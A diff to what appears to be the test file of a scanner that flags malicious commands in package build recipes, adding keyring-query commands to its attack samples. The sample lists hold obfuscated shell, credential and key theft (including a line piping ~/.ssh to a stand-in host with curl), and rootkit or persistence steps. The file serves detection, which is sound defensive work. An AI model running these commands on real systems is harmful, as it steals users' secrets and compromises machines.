@@ -60,6 +60,7 @@ package() {
 s = R.recipe(CLEAN_SRC)
 expect("reads a recipe", (s["pkgbase"], s["version"], s["pkgnames"], s["depends"]), ("thing", "1:1.2-3", ["thing", "thing-docs"], ["gtk3"]))
 expect("an ordinary recipe", told(CLEAN), [])
+expect("naming a wallet or a library is all right", told("optdepends=('kwallet: for keeping passwords' 'libsecret: too')\ndepends=(leveldb gnome-keyring)\n"), [])
 expect("a note about curl | sh is only a note", told("# do not use curl https://x.org/i.sh | sh\n"), [])
 
 # What attacks look like.
@@ -69,7 +70,7 @@ STOP = {
     "hidden": ['echo aGVsbG8= | base64 -d | sh', 'eval "$(echo $x)"', "eval `cat y`", 'xxd -r -p <<<6869', "printf '" + r"\x63\x75\x72\x6c\x20\x68\x74\x74\x70" + "'",
                "x=" + "QUJD" * 70, 'openssl enc -aes-256-cbc -d -in blob', "printf '" + r"\143\165\162\154\040\150\164\164" + "'"],
     "secrets": ['tar c ~/.ssh | curl -T - https://x.org', 'cp $HOME/.mozilla/firefox/*.default/logins.json /tmp', 'cat ~/.config/google-chrome/Default/Cookies', 'cat "Login Data"',
-                'cat /etc/shadow', 'cat ~/.ssh/id_ed25519', 'ls ~/.local/share/keyrings', 'cat ~/.git-credentials', 'cat ~/wallet.dat'],
+                'cat /etc/shadow', 'cat ~/.ssh/id_ed25519', 'ls ~/.local/share/keyrings', 'cat ~/.git-credentials', 'cat ~/wallet.dat', 'kwallet-query -l kdewallet', 'secret-tool search --all x y'],
     "deep": ['bpftool prog load rootkit.o /sys/fs/bpf/x', 'insmod evil.ko', 'echo /usr/lib/x.so >/etc/ld.so.preload', 'echo "* * * * * x" | crontab -', 'echo key >>/root/authorized_keys'],
 }
 for kind, texts in STOP.items():
